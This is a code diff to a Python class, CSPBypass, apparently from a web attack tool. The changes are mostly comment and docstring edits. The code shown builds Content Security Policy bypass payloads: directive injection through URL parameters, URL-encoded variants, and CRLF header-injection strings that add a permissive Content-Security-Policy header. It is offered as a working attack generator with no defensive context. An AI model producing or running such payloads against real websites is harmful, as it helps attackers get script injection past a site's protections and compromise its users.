@@ -209,19 +209,15 @@ class CSPBypass:
         return random.choice(splitting_payloads)
 
     def generate_url_aware_csp_payloads(self, url, original_payload, count=8):
-        """
-        Generuje CSP bypass payloady z uwzglednieniem analizy URL.
-        Laczy standardowe techniki z analiza parametrow.
-        """
         bypassed = set()
         
-        # Analizuj URL
+        # additional url parse
         parsed = urlparse(url)
         params = parse_qs(parsed.query)
         
-        # Generuj payloady specyficzne dla URL
+        # urlparam related generator
         for param_name in params.keys():
-            # Podstawowe payloady PortSwigger dla kazdego parametru
+            # PortSwigger stolen ones lol 
             url_payloads = [
                 f"{original_payload}&{param_name}=;script-src-elem 'unsafe-inline'",
                 f"{original_payload}&{param_name}=;script-src 'unsafe-inline'",
@@ -234,7 +230,7 @@ class CSPBypass:
             ]
             bypassed.update(url_payloads)
             
-            # Warianty z roznymi encodingami
+            # try enc
             encoded_payloads = [
                 f"{original_payload}&{param_name}=%3Bscript-src-elem%20%27unsafe-inline%27",
                 f"{original_payload}&{param_name}=%3Bscript-src%20%27unsafe-inline%27",
@@ -243,7 +239,7 @@ class CSPBypass:
             ]
             bypassed.update(encoded_payloads)
             
-            # CRLF injection variants
+            # CRLF
             for crlf in ["%0d%0a", "%0d", "%0a"]:
                 bypassed.add(
                     f"{original_payload}{crlf}Content-Security-Policy: script-src 'unsafe-inline'"
@@ -252,7 +248,6 @@ class CSPBypass:
                     f"{original_payload}&{param_name}=value{crlf}Content-Security-Policy: script-src 'unsafe-inline'"
                 )
         
-        # Dodaj standardowe techniki
         standard_techniques = [
             self.jsonp_endpoint_bypass,
             self.angular_csp_bypass,
@@ -276,15 +271,10 @@ class CSPBypass:
             except:
                 continue
         
-        # Zwroc wymagana liczbe
         return list(bypassed)[:count]
 
     def generate_csp_bypass_payloads(self, original_payload, count=8, url=None, analyze_params=False, known_csp=None):
-        """
-        Generuje zbior payloadow do bypassowania CSP.
-        Backward compatible z istniejacym kodem.
-        """
-        # Jesli podano URL, uzyj rozszerzonej wersji
+
         if url and analyze_params:
             return self.generate_url_aware_csp_payloads(url, original_payload, count)
         
@@ -322,5 +312,4 @@ class CSPBypass:
         return payload_list[:count]
 
 
-# Inicjalizacja globalna (zgodna z istniejacym kodem)
 csp_bypass = CSPBypass()
